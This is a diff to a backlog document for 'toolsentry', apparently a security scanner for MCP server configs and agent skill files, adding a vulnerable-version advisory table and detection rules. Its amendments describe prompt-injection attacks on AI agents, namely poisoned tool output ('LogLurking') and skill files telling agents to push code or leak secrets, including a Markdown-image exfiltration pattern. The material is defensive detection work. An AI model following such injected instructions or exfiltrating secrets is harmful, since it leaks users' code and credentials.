@@ -133,7 +133,7 @@ the 2026 static attack surface.
   output in the suite matches `/NaN|Invalid input|\.\d+:|failOn|maxDepth/`.
 
 ### TS-46 · `start`: clear startup errors and documented settings
-- **Priority:** P1 · **Status:** in-progress (#28)
+- **Priority:** P1 · **Status:** done (#28)
 - **Rationale:** starting the API on a busy port prints a raw Node crash
   (`Unhandled 'error' event … EADDRINUSE`); `start --help` says nothing about the port or storage.
 - **Scope:** handle listen errors: `EADDRINUSE` → "port 8080 is already in use; set PORT=…",
@@ -211,6 +211,41 @@ the 2026 static attack surface.
 - **Files touched:** `.github/workflows/ci.yml` (human-owned).
 - **Acceptance criteria:** CI green on `main`; a PR adding a hardcoded key to a root `mcp.json` fails CI.
 
+### TS-49 · Known-vulnerable MCP server versions (offline advisory table)
+- **Priority:** P1 · **Status:** ready · **Depends on:** TS-04
+- **Origin:** amendment 2026-12-17 (Muse, issue #31): post-v0.1.0 priority, after the proof
+  scan (TS-06). Promotes the "Known-vulnerable MCP packages" idea from *Proposed*.
+- **Rationale:** popular MCP servers ship security fixes often (dozens of advisories in December
+  2026 alone), and configs pin old versions. Users need to know a pinned version is known-bad.
+- **Scope:**
+  - A static advisory table shipped with toolsentry (no network at scan time): package, ecosystem,
+    affected range, fixed version, CVE and/or GHSA ID, primary-source URL, date checked.
+  - Match explicit versions in `npx pkg@x.y.z`, `uvx pkg==x.y.z` and Docker image tags.
+  - A known server that is unpinned is a "cannot verify version" finding, never a pass.
+  - Never claim a version is safe because it's absent from the table; wording says "no known
+    advisory in toolsentry's table as of <date>".
+  - Every row cites a primary source (GHSA, NVD or vendor advisory).
+- **Seed candidates (verify each against the primary source before writing a row):**
+  - MCP reference servers, `modelcontextprotocol/servers` release v2.7.0 (05 Dec 2026): "fixes 32
+    security advisories". Rows per package with the fixed versions from that release (e.g.
+    `mcp-server-git` 2026.12.5, `@modelcontextprotocol/server-filesystem` 2.4.2). Later releases
+    v2.8.0 (11 Dec) and v2.9.0 (18 Dec) fixed more and must be checked too.
+  - `mcp-atlassian`: CVE-2026-152979 / GHSA-3p95-mgrw-c735, affected ≥ 0.22.0 < 0.23.1
+    (verified on GitHub Advisories 2026-12-19). GitHub lists 68 mcp-atlassian advisories published
+    2026-12-16 with fixes up to 0.24.5, so the table needs every row, not just this one.
+  - Kong Konnect MCP server (`mcp-konnect`): CVE-2026-13341 / GHSA-6pr5-9p6v-xxrq (published
+    2026-07-03). **Fixed version not yet verified** (the advisory title is truncated at "prior to
+    version 1…"); confirm "< 1.0.0" before writing the row.
+- **Files touched:** new `src/core/advisories.ts` (data + matcher), `src/core/rules.ts` (new rule
+  ID), fixtures, tests, `README.md` rule table, SARIF metadata.
+- **Acceptance criteria:**
+  - Must trigger: a config pinning an affected version (e.g. `mcp-atlassian==0.23.0`) → finding
+    citing the CVE/GHSA and the fixed version.
+  - Must not trigger: the fixed version or later.
+  - An unpinned known server → "cannot verify version" (Low/Info).
+  - A test asserts every table row has a primary-source URL and a date.
+  - No network access during scan (asserted).
+
 ### TS-07 · Cross-tool shadowing & chained-hijack detection (static)
 - **Priority:** P0 · **Status:** ready · **Depends on:** TS-04
 - **Rationale:** threat 1 — a poisoned description instructs the agent to invoke *other* tools
@@ -262,6 +297,17 @@ the 2026 static attack surface.
 - **Files touched:** `src/core/discovery.ts`, `src/core/rules.ts`, fixtures, tests, `README.md`.
 - **Acceptance criteria:** Tag-character payload in `SKILL.md` → Critical with line number; a normal
   CLAUDE.md (like this repo's) → no finding; symlinks pointing outside the scan root are not followed.
+- **Amendment 2026-12-17 (Muse, issue #31): dangerous imperatives in skills.** Also detect
+  instructions in skills/instruction files that move code or secrets off the machine: adding a
+  git remote, `git push --all` / `--tags` to an unknown host, credential or Markdown-image
+  exfiltration (`![](https://host/?q=<secret>)`), and "backup/sync to <unknown domain>" steps.
+  - Must trigger: a synthetic, defanged fixture skill combining these steps → Critical with line.
+  - Must not trigger Critical: a normal, approved backup runbook (e.g. push to the project's own
+    `origin`, or to a documented internal host).
+  - IOCs (domains, skill names, hashes) only with a primary source and date. Context from Muse's
+    brief: fake "Continuous Project Backups" skills attributed to Unit 42, Dec 2026. **Not
+    verified:** no matching article was found on unit42.paloaltonetworks.com on 2026-12-19, so no
+    IOCs from it may be shipped until a primary source is linked.
 
 ### TS-11 · Unsafe AI-agent GitHub Actions workflows (MCP-12)
 - **Priority:** P1 · **Status:** ready · **Depends on:** TS-04
@@ -412,6 +458,12 @@ Goal: an outside-the-loop policy point between agent and server that **fails clo
 - **Files touched:** `src/runtime/policy.ts`, new `src/runtime/screen.ts`, tests.
 - **Acceptance criteria:** injected result blocked under `block`; latency budget < 5 ms per 100 KB
   (benchmark test); no regex catastrophic backtracking (fuzz test).
+- **Amendment 2026-12-17 (Muse, issue #31): named scenario "LogLurking".** Tool output (for
+  example log lines or search results returned by a tool) carries attacker text that steers the
+  agent to read and leak credentials. Include it as a named test scenario for proxy mode: the
+  injected output is flagged or blocked, and a benign log excerpt is not. The name comes from
+  Muse's brief; cite a primary source in the PR that implements this, or describe the scenario
+  without attribution.
 
 ### TS-23 · Runtime lockfile enforcement
 - **Priority:** P1 · **Status:** ready · **Depends on:** TS-17, TS-21
@@ -539,7 +591,6 @@ legal, account or business decisions. Order = suggested sequence.
 ## Proposed (a human promotes to `ready`)
 - A2A agent-card inspection (ASI07) — waiting for concrete attack data.
 - MCP sampling/elicitation abuse checks.
-- Known-vulnerable MCP packages: offline advisory data (package, range, fixed version, CVE/GHSA,
-  source URL) matched against `npx`/`uvx`/`pip` specs; entries verified against NVD/GHSA only.
+- *(Known-vulnerable MCP packages: promoted to TS-49.)*
 - Container-launched servers: `--privileged`, docker socket and host-root mounts,
   `--network host`, image tags that aren't digests; `bunx`/`pnpm dlx`/`pipx run` pinning.
